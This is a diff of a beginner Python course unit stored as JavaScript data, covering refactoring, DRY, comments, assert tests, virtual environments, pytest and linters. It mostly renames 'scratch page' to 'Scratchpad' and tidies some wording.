@@ -56,7 +56,7 @@ ICA.addUnit({
       "Now you can understand the last line, `total_with_tip([12.5, 8, 4.5], 20)`, without opening the function at all. The three prices add up to 25, and 25 plus 20 percent is 30.",
       "Changing how code is written without changing what it does is called **[[refactor|refactoring]]**. Renaming is the simplest kind. Lesson 2 shows more.",
       {h:"Your turn 1"},
-      "Open the scratch page (the **Try in Python Lab** link), delete what is in the editor, and type the **Before** program. The Lab adds the spaces at the start of each line for you, so type it key by key:",
+      "Open the Scratchpad (the **Try in Python Lab** link), delete what is in the editor, and type the **Before** program. The Lab adds the spaces at the start of each line for you, so type it key by key:",
       {ol:[
         "Type `def calc(l, t):` and press [[kbd:Enter]]. The Lab adds four spaces.",
         "Type `x = 0` and press [[kbd:Enter]].",
@@ -97,7 +97,7 @@ ICA.addUnit({
       {ex:"1020.0", label:"What both print", mono:true},
       "`0.15` is now `DISCOUNT_RATE`, so a reader knows what it is. If the store changes its discount, you change one line at the top instead of hunting for 0.15 everywhere. And `a` and `b` became `price` and `discount`.",
       {h:"Your turn 3"},
-      "This program works out one person’s pay for a few days of work, but its names explain nothing. Type it on the scratch page and run it. You should see `270.0`.",
+      "This program works out one person’s pay for a few days of work, but its names explain nothing. Type it on the Scratchpad and run it. You should see `270.0`.",
       {code:['d = 3','h = 7.5','r = 12','print(d * h * r)'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       "Now refactor it. Rename `d` to `days_worked` and `h` to `hours_per_day`. Turn `r` into a constant called `HOURLY_RATE` on the first line, with an empty line under it. Run after each change. The output must stay `270.0`. One answer is at the start of the next section."
     ]},
@@ -119,7 +119,7 @@ ICA.addUnit({
     ]},
     {h:"Common misconceptions", body:[
       {list:[
-        "**“Short code is good code.”** Clear code is good code. A one-line puzzle that takes five minutes to understand is worse than four plain lines.",
+        "**“Short code is good code.”** Clear code is good code. A one-line puzzle that takes a long time to understand is worse than four plain lines.",
         "**“Python checks my names.”** It only checks that a name exists. Whether the name makes sense is up to you.",
         "**“Renaming is risky, so leave bad names alone.”** Rename one name at a time and run after each change, and it is safe.",
         "**“Style rules are for experts.”** They help beginners most, because consistent code is easier to read while you are still learning."
@@ -139,7 +139,7 @@ ICA.addUnit({
     ]}
    ],
    apply:{intro:"Improve the names in a program of your own, in the Python Lab.", tasks:[
-     {t:"Rename a program of your own", how:["Pick a program you wrote in Unit 8, or the answer to any Python Lab challenge you solved. Paste it into the scratch page and press **▶ Run**. Write down the output.","Find every name that doesn’t say what it holds or does. Rename one at a time, in every place it is used, and run after each change. The output must not change.","If the program has a bare number whose meaning isn’t obvious, turn it into a constant at the top, in capital letters.","Run it one last time and compare the output with what you wrote down."], write:"Paste one before-and-after pair of names, and say why the new name is better."}
+     {t:"Rename a program of your own", how:["Pick a program you wrote in Unit 8, or the answer to any Python Lab challenge you solved. Paste it into the Scratchpad and press **▶ Run**. Write down the output.","Find every name that doesn’t say what it holds or does. Rename one at a time, in every place it is used, and run after each change. The output must not change.","If the program has a bare number whose meaning isn’t obvious, turn it into a constant at the top, in capital letters.","Run it one last time and compare the output with what you wrote down."], write:"Paste one before-and-after pair of names, and say why the new name is better."}
    ], proof:"A program of your own with clear names and at least one constant, and the same output as before you started."},
    read:[
      {book:"missing", where:"“Code Quality” (the introduction)", note:"Fast-moving and written for computer science students. Read the opening for now; Lesson 7 comes back to it."}
@@ -157,14 +157,14 @@ ICA.addUnit({
    learn:[
     {h:"One idea, one place", body:[
       {lead:"A function gives a name to a job. When the same job appears in three places, give it a name once and use it three times."},
-      "Here a community group prints its volunteer schedule. The names were typed in different ways, so each one is cleaned with `.strip()` (remove spaces at both ends) and `.title()` (capital first letter), from Unit 8:",
+      "Here a community group prints its volunteer schedule. The names were typed in different ways, so each one is cleaned with `.strip()`, which removes spaces at both ends, and `.title()`, which gives each word a capital first letter and makes the other letters lowercase. You met both in Unit 8:",
       {code:['print("Monday: " + "  amara ".strip().title())','print("Tuesday: " + " KENJI".strip().title())','print("Wednesday: " + "lucía ".strip().title())'].join("\n"), lang:"py", label:"Before: the same idea three times", pylab:"pl-hello"},
       {ex:"Monday: Amara\nTuesday: Kenji\nWednesday: Lucía", label:"What it prints", mono:true},
       "It works. But suppose the group decides to show names in capital letters. You’d have to change three lines and hope you didn’t miss one. Give the repeated idea a name, once:",
       {code:['def clean_name(raw):','    return raw.strip().title()','','','print("Monday: " + clean_name("  amara "))','print("Tuesday: " + clean_name(" KENJI"))','print("Wednesday: " + clean_name("lucía "))'].join("\n"), lang:"py", label:"After: one function, used three times", pylab:"pl-hello"},
       "The output is the same. Now the rule “how we clean a name” is in one place, line 2. This idea has a name: **[[dry|DRY]]**, short for Don’t Repeat Yourself. Each piece of knowledge, such as a rule or a calculation, should be written down in one place.",
       {h:"Your turn 1"},
-      "Type the After program on the scratch page, key by key:",
+      "Type the After program on the Scratchpad, key by key:",
       {ol:[
         "Type `def clean_name(raw):` and press [[kbd:Enter]]. The Lab adds four spaces.",
         "Type `return raw.strip().title()` and press [[kbd:Enter]] three times. Tap **⌫** 4 times, so the cursor is at the left edge.",
@@ -195,7 +195,7 @@ ICA.addUnit({
         "Each function **returns** its answer instead of printing it. The caller decides what to do with the result."
       ]},
       {h:"Your turn 3"},
-      "Type this program on the scratch page and run it. After `total = total + p`, press [[kbd:Enter]] and tap **⌫** 4 times before the `print` line.",
+      "Type this program on the Scratchpad and run it. After `total = total + p`, press [[kbd:Enter]] and tap **⌫** 4 times before the `print` line.",
       {code:['prices = [4.5, 12, 3.25]','total = 0','for p in prices:','    total = total + p','print(f"Total: {total:.2f}")'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       {ex:"Total: 19.75", label:"Expected output", mono:true},
       "Now extract a function called `total_cost(prices)` that **returns** the total. Work in small steps, and run after each one. The output must stay `Total: 19.75`.",
@@ -232,7 +232,7 @@ ICA.addUnit({
     ]}
    ],
    try:[
-    {id:"t2u10-l1-x3", after:1, type:"mcq", q:"Tomás sees the same five lines that tidy up a postal code in two places in his script. A friend says “DRY! Make a function.” When is that **most** clearly the right call?", options:[
+    {id:"t2u10-l1-x3", after:1, type:"mcq", q:"Tomás sees the same five lines that tidy up a postal code in two places in his script. A friend says “DRY! Make a function.” When is that **most** clearly the right choice?", options:[
       {t:"When both places tidy postal codes for the same reason", ok:true, why:"Right. Then a rule change should apply to both. DRY is about one piece of knowledge being kept in one place. If the rule changes, one function means one change."},
       {t:"Whenever any two pieces of code look similar", why:"Look-alike code that changes for different reasons should often stay separate. Merging it ties together things that aren’t really the same."},
       {t:"Only when the repeated code is more than 20 lines long", why:"Length isn’t the test. Even a one-line rule repeated in many places is worth a name if it’s the same knowledge."},
@@ -253,7 +253,7 @@ ICA.addUnit({
     ]}
    ],
    apply:{intro:"Split a program of your own into small functions, in the Python Lab or in an editor on a computer.", tasks:[
-     {t:"Extract one function", how:["Pick a program you wrote in Unit 8 or 10 that does two or more jobs. Paste it into the scratch page, run it and write down the output.","Choose one job and move it into a function with a clear name that **returns** its result. Run it: the output must not change.","If the same idea appears three times, move it into one function too. Run again.","On a computer with Git, commit after each step with a clear message."], write:"Paste your new function and the line that calls it. Did the output stay the same?"}
+     {t:"Extract one function", how:["Pick a program you wrote in Unit 8 or 10 that does two or more jobs. Paste it into the Scratchpad, run it and write down the output.","Choose one job and move it into a function with a clear name that **returns** its result. Run it: the output must not change.","If the same idea appears three times, move it into one function too. Run again.","On a computer with Git, commit after each step with a clear message."], write:"Paste your new function and the line that calls it. Did the output stay the same?"}
    ], proof:"A program of your own with at least one extracted function that returns its result, and the same output as before."},
    read:[
      {book:"thinkpy", where:"Chapter 6, “Return Values” → 6.4 Incremental development", note:"Downey’s advice to add and test only a little code at a time is the same rhythm as safe refactoring."}
@@ -283,12 +283,12 @@ ICA.addUnit({
       {list:["A decision that looks wrong but isn’t: “Round down: the venue charges per full hour.”","A workaround for something outside your control: “The scale sends grams, not kilograms.”","A warning: “This file can be very large.”"]},
       "If you find yourself writing a comment to explain what a name means, rename the thing instead.",
       {h:"Your turn 1"},
-      "Type the **Before** program on the scratch page and run it: `43.2`. Then make it match the After version: delete the two comments that repeat the code, rename `rate` to `MEMBER_RATE` (in both places), and add the comment that explains why. Run again. The output must still be `43.2`."
+      "Type the **Before** program on the Scratchpad and run it: `43.2`. Then make it match the After version: delete the two comments that repeat the code, rename `rate` to `MEMBER_RATE` (in both places), and add the comment that explains why. Run again. The output must still be `43.2`."
     ]},
     {h:"A wrong comment is worse than none", body:[
       "PEP 8 warns that comments which contradict the code are worse than no comments. A reader can’t tell which one is right, and most readers trust the comment.",
       {h:"Your turn 2"},
-      "The club’s real rule is **15% off** for members. Type this program on the scratch page and run it:",
+      "The club’s real rule is **15% off** for members. Type this program on the Scratchpad and run it:",
       {code:['# Members get 10% off at the club café.','MEMBER_RATE = 0.85','total = 48 * MEMBER_RATE','print(total)'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       {ex:"40.8", label:"What it prints", mono:true},
       "The code takes 15% off (48 × 0.85 = 40.8), but the comment says 10%. The code follows the real rule, so the **comment** is wrong. Fix the comment so that it says 15%, and run again: still `40.8`. If the code had been wrong, you would fix the code instead. Either way, the two must agree.",
@@ -308,7 +308,7 @@ ICA.addUnit({
       "For a longer docstring, write one short summary line, then an empty line, then the details, such as limits and special cases:",
       {code:['def split_bill(total, people):','    """Return each person\'s share, rounded to 2 decimal places.','','    people must be 1 or more.','    """','    return round(total / people, 2)'].join("\n"), lang:"py", label:"A longer docstring"},
       {h:"Your turn 3"},
-      "Type this on the scratch page, key by key. After `def to_minutes(hours):` and [[kbd:Enter]], the Lab adds four spaces, so the docstring and the `return` line are indented for you. After the `return` line, press [[kbd:Enter]] three times and tap **⌫** 4 times before `help(to_minutes)`.",
+      "Type this on the Scratchpad, key by key. After `def to_minutes(hours):` and [[kbd:Enter]], the Lab adds four spaces, so the docstring and the `return` line are indented for you. After the `return` line, press [[kbd:Enter]] three times and tap **⌫** 4 times before `help(to_minutes)`.",
       {code:['def to_minutes(hours):','    """Turn a number of hours into minutes."""','    return hours * 60','','','help(to_minutes)','print(to_minutes(1.5))'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       {ex:"Help on function to_minutes in module __main__:\n\nto_minutes(hours)\n    Turn a number of hours into minutes.\n\n90.0", label:"Expected output", mono:true},
       "Then add a docstring of your own to `clean_name` from Lesson 2, and check it with `help(clean_name)`.",
@@ -332,8 +332,8 @@ ICA.addUnit({
       {t:"`# d is the discount` above `d = 0.1`", b:1, why:"This comment is patching a poor name. Rename `d` to `discount` and delete the comment."},
       {t:"`# Workaround: the scale sends weights in grams, not kg`", b:0, why:"A trap that future readers need to know about. Exactly what comments are for."}
     ]},
-    {id:"t2u10-l7-x2", after:1, type:"spot", q:"Fatima’s café program. The club’s rule is that members get 20% off. Tap each comment that should be **fixed or deleted**.", ask:"should be fixed or deleted", mono:true, parts:[
-      {t:"# Members get 25% off.", flag:true, why:"Wrong: the rule is 20%, and the code below uses 0.8, which is 20% off. A wrong comment is worse than none. Change it to 20%."}, "\n", "MEMBER_RATE = 0.8", "\n", {t:"# multiply price by rate", flag:true, why:"It only repeats the next line. Delete it."}, "\n", "total = price * MEMBER_RATE", "\n", {t:"# Round down: the till can’t take coins under 10 cents.", flag:false, why:"It explains a reason the code can’t show. Keep it."}, "\n", "total = int(total * 10) / 10", "\n", {t:"# old: total = price * 0.75", flag:true, why:"Old code kept as a comment. Git keeps the history, so delete it."}
+    {id:"t2u10-l7-x2", after:1, type:"spot", q:"Here is Fatima’s café program. The club’s rule is that members get 20% off. Tap each comment that should be **fixed or deleted**.", ask:"should be fixed or deleted", mono:true, parts:[
+      {t:"# Members get 25% off.", flag:true, why:"Wrong: the rule is 20%, and the code below uses 0.8, which is 20% off. A wrong comment is worse than none. Change it to 20%."}, "\n", "MEMBER_RATE = 0.8", "\n", {t:"# multiply price by rate", flag:true, why:"It only repeats the next line. Delete it."}, "\n", "total = price * MEMBER_RATE", "\n", {t:"# Round down: the register can’t take coins under 10 cents.", flag:false, why:"It explains a reason the code can’t show. Keep it."}, "\n", "total = int(total * 10) / 10", "\n", {t:"# old: total = price * 0.75", flag:true, why:"Old code kept as a comment. Git keeps the history, so delete it."}
     ]},
     {id:"t2u10-l7-x1", after:2, type:"mcq", q:"Kenji runs this program. What does `help(area)` show under the function’s name?\n\n`# Used by the garden planner.`\n`def area(width, length):`\n`    \"\"\"Return the area of a rectangle in square meters.\"\"\"`\n`    return width * length`", options:[
       {t:"Return the area of a rectangle in square meters.", ok:true, why:"Right. The docstring is the text in triple quotes on the first line inside the function, and that is what `help()` shows."},
@@ -343,7 +343,7 @@ ICA.addUnit({
     ]}
    ],
    apply:{intro:"Tidy the comments in a program of your own and give each function a docstring. Use the Python Lab.", tasks:[
-     {t:"Comments and docstrings for your own program", how:["Use the program you improved in Lesson 1 or 2, or any program you wrote in Unit 8. Paste it into the scratch page and run it.","Delete every comment that only repeats the code. Fix any comment that no longer matches the code.","Add one comment that explains a **why**: a reason or a decision.","Give each function a one-line docstring, and check it with `help(name_of_function)`.","Run the program again: the output must not change (apart from what `help()` adds)."], write:"Paste one docstring and one “why” comment you wrote."}
+     {t:"Comments and docstrings for your own program", how:["Use the program you improved in Lesson 1 or 2, or any program you wrote in Unit 8. Paste it into the Scratchpad and run it.","Delete every comment that only repeats the code. Fix any comment that no longer matches the code.","Add one comment that explains a **why**: a reason or a decision.","Give each function a one-line docstring, and check it with `help(name_of_function)`.","Run the program again: the output must not change (apart from what `help()` adds)."], write:"Paste one docstring and one “why” comment you wrote."}
    ], proof:"A program with a docstring on each function, at least one comment that explains why, no comments that repeat the code, and the same output as before."},
    read:[
      {book:"thinkpy", where:"Chapter 7, “Iteration and Search” → 7.7 Doctest", note:"Another use for docstrings: small examples inside them that Python can check."}
@@ -376,7 +376,7 @@ ICA.addUnit({
       {ex:"All checks passed", label:"What it prints", mono:true},
       "Each **[[assertion]]** compares the **actual** answer (what the function gives) with the **expected** answer (what you worked out yourself) using `==`. All three comparisons are True, so the program reaches the last line.",
       {h:"Your turn 1"},
-      "Type the program above on the scratch page. After the `return` line, press [[kbd:Enter]] three times and tap **⌫** 4 times, so the `assert` lines start at the left edge. Press **▶ Run**: you should see `All checks passed`.",
+      "Type the program above on the Scratchpad. After the `return` line, press [[kbd:Enter]] three times and tap **⌫** 4 times, so the `assert` lines start at the left edge. Press **▶ Run**: you should see `All checks passed`.",
       "Now break one test on purpose: change `== 30` on line 5 to `== 31`, and run. The Lab shows `AssertionError` on line 5, and nothing is printed. This time the **test** was wrong, not the function: 90 ÷ 3 really is 30. When an assert fails, always ask which one is wrong, the code or the test. Change it back to `30`.",
       "You can add a message after a comma. Change line 7 to `assert split_bill(10, 4) == 2.5, \"four people\"`. Python shows the message only when that check fails.",
       {h:"Your turn 2"},
@@ -403,7 +403,7 @@ ICA.addUnit({
       {ex:"All checks passed", label:"What it prints", mono:true},
       "`assert is_leap_year(2024)` checks that the answer is True. `assert not is_leap_year(2023)` checks that it is False. Both pass. But the function ignores the century rule, so `is_leap_year(1900)` returns True, and 1900 was not a leap year. The tests passed because they didn’t ask the right questions. That is Dijkstra’s point: tests only check the cases you thought of.",
       {h:"Your turn 3"},
-      "Type the program above on the scratch page and run it: `All checks passed`. Then add two edge-case tests above the `print` line:",
+      "Type the program above on the Scratchpad and run it: `All checks passed`. Then add two edge-case tests above the `print` line:",
       {code:['assert not is_leap_year(1900), "1900 was not a leap year"','assert is_leap_year(2000), "2000 was a leap year"'].join("\n"), lang:"py", label:"Add these two lines", pylab:"pl-hello"},
       "Run again. The Lab shows `AssertionError` on line 7, and Python says `1900 was not a leap year`. The test found the bug. Now fix the function: replace its `return` line with these five lines, which check the special cases first.",
       {code:['def is_leap_year(year):','    if year % 400 == 0:','        return True','    if year % 100 == 0:','        return False','    return year % 4 == 0'].join("\n"), lang:"py", label:"The fixed function", pylab:"pl-hello"},
@@ -450,7 +450,7 @@ ICA.addUnit({
       {id:"t2u10-l2-x8", after:3, type:"explain", q:"A function `is_leap_year(year)` returns `year % 4 == 0`, and its tests for 2024 and 2023 both pass. Explain why passing tests don’t prove it is correct, and what that means for how you test.", hint:"Which years did the tests ask about? Is 1900 a leap year?", model:"Tests only check the cases someone thought to write. This was Dijkstra’s point: tests can show that bugs are there, but not that there are none. Here both tests pass, yet the function is wrong for century years. It says 1900 was a leap year, but century years are leap years only if they divide by 400. The tests didn’t ask the right questions. Adding checks such as `assert not is_leap_year(1900)` and `assert is_leap_year(2000)` would expose the bug. So choose edge cases on purpose. Treat tests as one safety net among several, alongside reading the code and checklists.", points:["Says tests only check the cases that were written", "Explains the leap-year bug for century years such as 1900", "Suggests adding edge-case tests (1900, 2000)", "Says passing tests are one safety net, not proof of no bugs"]}
    ],
    apply:{intro:"Write real tests for a function of your own, in the Python Lab.", tasks:[
-     {t:"Tests that catch a bug", how:["Paste a function you wrote earlier into the scratch page (for example `clean_name` from Lesson 2 or `total_cost` from Lesson 2’s Your turn 3).","Write at least four `assert` lines under it: a normal case, and three edge cases such as an empty string or list, a single item, and a zero. Work out each expected answer yourself first. Run: `All checks passed` (add that `print` line at the end).","Now put a small bug into the function on purpose (for example, remove `.strip()`). Run again. Which assert caught it?","Remove the bug and run once more."], write:"Paste your asserts. Which one caught the bug, and which didn’t?"}
+     {t:"Tests that catch a bug", how:["Paste a function you wrote earlier into the Scratchpad (for example `clean_name` from Lesson 2 or `total_cost` from Lesson 2’s Your turn 3).","Write at least four `assert` lines under it: a normal case, and three edge cases such as an empty string or list, a single item, and a zero. Work out each expected answer yourself first. Run: `All checks passed` (add that `print` line at the end).","Now put a small bug into the function on purpose (for example, remove `.strip()`). Run again. Which assert caught it?","Remove the bug and run once more."], write:"Paste your asserts. Which one caught the bug, and which didn’t?"}
    ], proof:"A function with at least four `assert` tests in the Python Lab, including edge cases, and a note on which test caught a deliberate bug. The Lab challenge “Write tests with assert” solved."},
    read:[
      {book:"atbs", where:"Chapter 5, “Debugging” → Assertions"},
@@ -473,7 +473,7 @@ ICA.addUnit({
       "Python’s **[[standard-library|standard library]]** is the set of modules that come with every Python, such as `statistics`, `random`, `math` and `pathlib`. You import them and use them straight away.",
       "A **package** is code that someone else has published for others to reuse. Most Python packages are listed on the **Python Package Index**, **PyPI** for short (pypi.org). You install them with **[[pip]]**, Python’s installer, which downloads them from PyPI. Each package your project needs is a **[[dependency]]**: the project depends on it to run.",
       {h:"Your turn 1"},
-      "On the scratch page, type and run:",
+      "On the Scratchpad, type and run:",
       {code:['import statistics','','print(statistics.mean([2, 4, 9]))'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       {ex:"5", label:"Expected output", mono:true},
       "`statistics` is part of the standard library, so it just works. Now add a line at the top: `import requests`. Run again. The Lab stops with `ModuleNotFoundError` on line 1, and Python says `No module named 'requests'`. `requests` is a package, not part of the standard library, and it isn’t installed in the Lab. Delete that line again."
@@ -481,7 +481,7 @@ ICA.addUnit({
     {h:"Virtual environments", body:[
       "On a computer, you could install every package into the one Python on your computer. That causes trouble. Project A needs version 1 of a package and project B needs version 2. Some operating systems even refuse such installs, to protect their own tools.",
       "The answer is a **[[virtual-environment|virtual environment]]**: a folder that holds a private set of packages for one project. Think of a separate toolbox for each job. Python’s built-in `venv` module creates one:",
-      {code:"python3 -m venv .venv", lang:"sh", label:"Create it (macOS, Linux, ChromeOS)", cap:"On Windows: `py -m venv .venv`. This makes a folder called `.venv`. The dot at the start keeps it out of the way in folder lists."},
+      {code:"python3 -m venv .venv", lang:"sh", label:"Create it (macOS, Linux, ChromeOS)", cap:"On Windows: `py -m venv .venv`. This makes a folder called `.venv`. On macOS, Linux and ChromeOS, the dot at the start hides the folder in normal folder lists."},
       "**What `-m` means:** `python3 -m venv` tells Python to run the tool (module) called `venv` that belongs to this Python. You’ll use the same pattern for pip and pytest: `python3 -m pip`, `python3 -m pytest`. It makes sure the tool belongs to the Python you named, not to some other Python on the computer.",
       "Then **activate** the environment. This tells this terminal window to use the environment’s Python and packages:",
       {table:[
@@ -525,7 +525,7 @@ ICA.addUnit({
         "Type `python -m pip install pytest` and wait for `Successfully installed`.",
         "Type `python -m pip freeze`. You should see five or six lines, including `pytest==` and a version number.",
         "Save the list with the command for your system from the table above.",
-        "Type `notepad requirements.txt` (Windows) or `cat requirements.txt` (macOS, Linux) to look inside. The same lines are in the file.",
+        "Type `notepad requirements.txt` (Windows) or `cat requirements.txt` (macOS, Linux, ChromeOS) to look inside. The same lines are in the file.",
         "Type `deactivate`. The `(.venv)` disappears. Activate again before the next lesson."
       ]}
     ]},
@@ -555,7 +555,7 @@ ICA.addUnit({
       ["`deactivate`","Leaves the virtual environment","The terminal goes back to the system’s Python."]
     ]},
     {id:"t2u10-l3-x4", after:2, type:"mcq", q:"Tomás clones Mei’s project. The README says “run `python3 app.py`”. He gets `ModuleNotFoundError: No module named 'requests'`. What’s the most likely fix?", options:[
-      {t:"Create and activate a virtual environment, then `python3 -m pip install -r requirements.txt`", ok:true, why:"Right. The repository contains the list of packages but not the installed packages (that’s correct). He has to install them on his computer."},
+      {t:"Create and activate a virtual environment, then `python3 -m pip install -r requirements.txt`", ok:true, why:"Right. The repository contains the list of packages but not the installed packages, which is how it should be. So he has to install them on his computer."},
       {t:"Ask Mei to commit her `.venv` folder", why:"Her environment is built for her computer and Python version; it often won’t work elsewhere. The requirements file is the portable answer."},
       {t:"Copy `requests` code into the project by hand", why:"That loses updates and security fixes and makes the project harder to maintain. Install it with pip."},
       {t:"Rename `app.py` to `requests.py`", why:"That would make Python import your own file instead of the real package, causing confusing errors."}
@@ -606,7 +606,7 @@ ICA.addUnit({
         "The tests don’t print anything. pytest reports the results for you."
       ]},
       {h:"Your turn 1"},
-      "The Python Lab can’t run pytest, but it can run the same structure. Paste this into the scratch page (tap **Copy** on the sample), and run it:",
+      "The Python Lab can’t run pytest, but it can run the same structure. Paste this into the Scratchpad (tap **Copy** on the sample), and run it:",
       {code:['def split_bill(total, people):','    """Return each share, rounded to 2 decimal places."""','    return round(total / people, 2)','','','def test_even_split():','    assert split_bill(90, 3) == 30','','','def test_rounds_to_cents():','    assert split_bill(10, 3) == 3.33','','','def test_one_person_pays_all():','    assert split_bill(42.5, 1) == 42.5','','','test_even_split()','test_rounds_to_cents()','test_one_person_pays_all()','print("All tests passed")'].join("\n"), lang:"py", label:"Paste this", pylab:"pl-hello"},
       {ex:"All tests passed", label:"Expected output", mono:true},
       "The three lines near the end **call** the test functions by hand. pytest does that part for you. Now change line 3 to `return total // people` and run again. The Lab stops with `AssertionError` on line 11, inside `test_rounds_to_cents`. The third test never ran, so you don’t know whether it passes. pytest solves exactly this."
@@ -680,11 +680,11 @@ ICA.addUnit({
       ["`.` (a dot after the file name)","One test passed","pytest prints one character per test: a dot for each pass."],
       ["`F`","One test failed: an assert was false","F marks a failure. The details appear further down."],
       ["`E       assert 3 == 3.33`","The actual value was 3; the test expected 3.33","The `E` lines show both sides of the failed comparison."],
-      ["`2 failed, 1 passed in 0.02s`","The summary of the whole run","The last line totals everything, so you know whether the run is all green."]
+      ["`2 failed, 1 passed in 0.02s`","The summary of the whole run","The last line totals everything, so you know whether every test passed."]
     ]},
     {id:"t2u10-l2-x7", after:4, type:"sort", q:"Amara is checking her club’s event page before publishing. Which checks need a person, and which can a tool do reliably?", buckets:["A tool can check this","Needs a person"], items:[
       {t:"The HTML has no unclosed or wrongly nested tags", b:0, why:"The W3C validator checks HTML syntax automatically."},
-      {t:"The event date and the venue are correct", b:1, why:"Only someone who knows the event can tell whether “14 March, Town Hall” is right."},
+      {t:"The event date and the venue are correct", b:1, why:"Only someone who knows the event can tell whether “March 14, Town Hall” is right."},
       {t:"The Console shows no JavaScript errors", b:0, why:"Errors appear in the Console automatically; you just have to look."},
       {t:"The alt text actually describes what the photo shows", b:1, why:"A tool can find a **missing** alt attribute, but only a person can judge whether the words fit the picture."},
       {t:"The page makes sense to someone new to the club", b:1, why:"Clarity for a real reader is a human judgment. Ask someone to try it."}
@@ -720,7 +720,7 @@ ICA.addUnit({
       {list:[
         "Indent by **4 spaces** per level.",
         "Put a space **after** each comma, and spaces **around** `=` and math signs such as `*` and `+`.",
-        "No spaces just inside brackets: `area(3, 4)`, not `area( 3, 4 )`.",
+        "No spaces just inside parentheses: `area(3, 4)`, not `area( 3, 4 )`.",
         "Leave **two empty lines** before and after a function at the top level.",
         "Keep lines short: PEP 8 suggests at most 79 characters; many teams allow a little more."
       ]},
@@ -728,19 +728,19 @@ ICA.addUnit({
       {code:['def area(w,h) :','  return w*h','prices=[ 4,5 ,6 ]','print( area(3,4),prices )'].join("\n"), lang:"py", label:"Messy layout", pylab:"pl-hello"},
       {ex:"12 [4, 5, 6]", label:"What it prints", mono:true},
       {h:"Your turn 1"},
-      "Tap **Copy** on the messy code and paste it into the scratch page. Run it: `12 [4, 5, 6]`. Now fix the layout by hand, using the five rules above: four spaces before `return`, spaces after commas and around `=` and `*`, no space before the colon or inside the brackets, and two empty lines after the function. Run again. The output must still be `12 [4, 5, 6]`. One answer is in the next section."
+      "Tap **Copy** on the messy code and paste it into the Scratchpad. Run it: `12 [4, 5, 6]`. Now fix the layout by hand, using the five rules above: four spaces before `return`, spaces after commas and around `=` and `*`, no space before the colon or inside the parentheses, and two empty lines after the function. Run again. The output must still be `12 [4, 5, 6]`. One answer is in the next section."
     ]},
     {h:"Formatters: layout done for you", body:[
       "A **[[formatter]]** is a tool that rewrites your code’s layout automatically: spaces, line breaks, quotes. It never changes what the code does. For Python, **Black** and **Ruff** (with the command `ruff format`) are popular free formatters. For HTML, CSS and JavaScript, **Prettier** is widely used.",
       "Here is what `ruff format` made of the messy code. Black gives the same result. Compare it with your answer to Your turn 1:",
       {code:['def area(w, h):','    return w * h','','','prices = [4, 5, 6]','print(area(3, 4), prices)'].join("\n"), lang:"py", label:"After `ruff format`", pylab:"pl-hello"},
-      "Four-space indent, spaces after commas and around `*` and `=`, no extra spaces inside brackets, two empty lines after the function. On a computer, many code editors can run a formatter every time you save, so you never have to think about layout."
+      "Four-space indent, spaces after commas and around `*` and `=`, no extra spaces inside parentheses, two empty lines after the function. On a computer, many code editors can run a formatter every time you save, so you never have to think about layout."
     ]},
     {h:"Linters: a proofreader for code", body:[
       "A **[[linter]]** reads your code **without running it** and warns about likely mistakes and risky patterns. For Python, **Ruff** (`ruff check`) and **Pylint** are examples; for JavaScript, **ESLint**. A linter finds things a formatter doesn’t care about. This file has a typo, `mesage`, on its last line:",
       {code:['import os','','','def greet(name):','    message = f"Hello, {name}!"','    print(mesage)'].join("\n"), lang:"py", label:"lint_me.py", pylab:"pl-hello"},
       {h:"Your turn 2"},
-      "Paste `lint_me.py` into the scratch page and run it. The Lab says that the program ran but printed nothing. **No error**, although there is a typo! The function is defined but never called, so Python never reaches the bad line.",
+      "Paste `lint_me.py` into the Scratchpad and run it. The Lab says that the program ran but printed nothing. **No error**, although there is a typo! The function is defined but never called, so Python never reaches the bad line.",
       "Now add two empty lines and `greet(\"Ana\")` at the end, and run again. This time the Lab shows `NameError` on line 6, and Python says `name 'mesage' is not defined. Did you mean: 'message'?`. The bug was there all along. It only showed up when that line ran.",
       "A linter finds this kind of bug **before** anything runs. Here is what Ruff reports for `lint_me.py` without the `greet(\"Ana\")` line:",
       {ex:"lint_me.py:1:8: F401 [*] `os` imported but unused\nlint_me.py:5:5: F841 Local variable `message` is assigned to but never used\nlint_me.py:6:11: F821 Undefined name `mesage`\nFound 3 errors.", label:"`ruff check --output-format concise lint_me.py` (shortened)", mono:true},
@@ -785,7 +785,7 @@ ICA.addUnit({
    ],
    try:[
     {id:"t2u10-l1-x5", after:1, type:"spot", q:"Ruff’s formatter will rewrite this code. Tap each line it will **change**.", ask:"changed by the formatter", mono:true, parts:[
-      {t:"def total(a,b) :", flag:true, why:"The formatter adds a space after the comma and removes the space before the colon: `def total(a, b):`."}, "\n", {t:"  return a+b", flag:true, why:"Two-space indent becomes four spaces, and `a+b` becomes `a + b`."}, "\n", {t:"# Prices include tax", flag:false, why:"A well-formed comment, so the line itself stays as it is. (The formatter adds two empty lines above it, after the function, but it doesn’t change this line.)"}, "\n", {t:"print(total(2, 3))", flag:false, why:"Already formatted: no spaces inside brackets, one after the comma."}, "\n", {t:"items=[1,2]", flag:true, why:"Becomes `items = [1, 2]`: spaces around `=` and after commas."}
+      {t:"def total(a,b) :", flag:true, why:"The formatter adds a space after the comma and removes the space before the colon: `def total(a, b):`."}, "\n", {t:"  return a+b", flag:true, why:"Two-space indent becomes four spaces, and `a+b` becomes `a + b`."}, "\n", {t:"# Prices include tax", flag:false, why:"A well-formed comment, so the line itself stays as it is. (The formatter adds two empty lines above it, after the function, but it doesn’t change this line.)"}, "\n", {t:"print(total(2, 3))", flag:false, why:"Already formatted: no spaces inside parentheses, one after the comma."}, "\n", {t:"items=[1,2]", flag:true, why:"Becomes `items = [1, 2]`: spaces around `=` and after commas."}
     ]},
     {id:"t2u10-l1-x4", after:2, type:"match", q:"Match each tool or document with its job.", pairs:[
       ["Formatter (Black, `ruff format`, Prettier)","Rewrites layout automatically; never changes behavior","Formatters only move spaces, line breaks and quotes, so you can run them on every save."],
@@ -814,7 +814,7 @@ ICA.addUnit({
   },
   /* ===================== LESSON 8 · Project files ===================== */
   {id:"t2u10-l10", title:"Project files: README, .gitignore, secrets and a license", minutes:60,
